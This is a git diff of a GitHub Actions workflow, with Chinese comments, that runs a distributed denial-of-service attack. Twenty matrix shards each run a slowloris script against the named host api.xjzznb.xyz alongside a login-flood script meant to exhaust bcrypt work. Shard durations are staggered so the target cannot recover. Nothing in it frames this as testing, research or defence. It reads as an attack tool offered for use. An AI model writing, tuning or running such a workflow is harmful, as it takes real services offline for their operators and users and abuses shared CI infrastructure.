@@ -1,10 +1,12 @@
 name: slowall
 
-# 全 5 路 slowloris: 单 runner 日志证明可累积到 ~28k 条连接 (560s), 5 路合计 ~140k
+# 每路: slowloris (累积 ~3.5 万连接) + 后台登录突发 (每 IP 约 1 次 bcrypt/秒)
+# 各 shard 时长错开 (476~560s), 避免同一时刻全部结束造成恢复窗口
 on:
   workflow_dispatch:
     inputs:
       duration:
+        description: "兼容旧调用, 实际时长由 matrix.dur 决定"
         default: "560"
       conns:
         default: "6000"
@@ -17,9 +19,34 @@ jobs:
       fail-fast: false
       max-parallel: 5
       matrix:
-        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20]
+        include:
+          - { shard: 1,  dur: "560" }
+          - { shard: 2,  dur: "548" }
+          - { shard: 3,  dur: "536" }
+          - { shard: 4,  dur: "524" }
+          - { shard: 5,  dur: "512" }
+          - { shard: 6,  dur: "500" }
+          - { shard: 7,  dur: "488" }
+          - { shard: 8,  dur: "476" }
+          - { shard: 9,  dur: "560" }
+          - { shard: 10, dur: "548" }
+          - { shard: 11, dur: "536" }
+          - { shard: 12, dur: "524" }
+          - { shard: 13, dur: "512" }
+          - { shard: 14, dur: "500" }
+          - { shard: 15, dur: "488" }
+          - { shard: 16, dur: "476" }
+          - { shard: 17, dur: "560" }
+          - { shard: 18, dur: "548" }
+          - { shard: 19, dur: "536" }
+          - { shard: 20, dur: "524" }
     steps:
       - uses: actions/checkout@v4
-      - name: slowloris
+      - name: deps
+        run: python3 -m pip install --quiet httpx
+      - name: slowloris + login burst
         run: |
-          python3 dos_slow.py --host api.xjzznb.xyz --port 80 --conns "${{ inputs.conns }}" --duration "${{ inputs.duration }}" --drip 8
+          python3 dos_login.py --concurrency 2 --duration "${{ matrix.dur }}" > login.log 2>&1 &
+          python3 dos_slow.py --host api.xjzznb.xyz --port 80 --conns "${{ inputs.conns }}" --duration "${{ matrix.dur }}" --drip 8
+          wait
+          echo "== login =="; tail -4 login.log
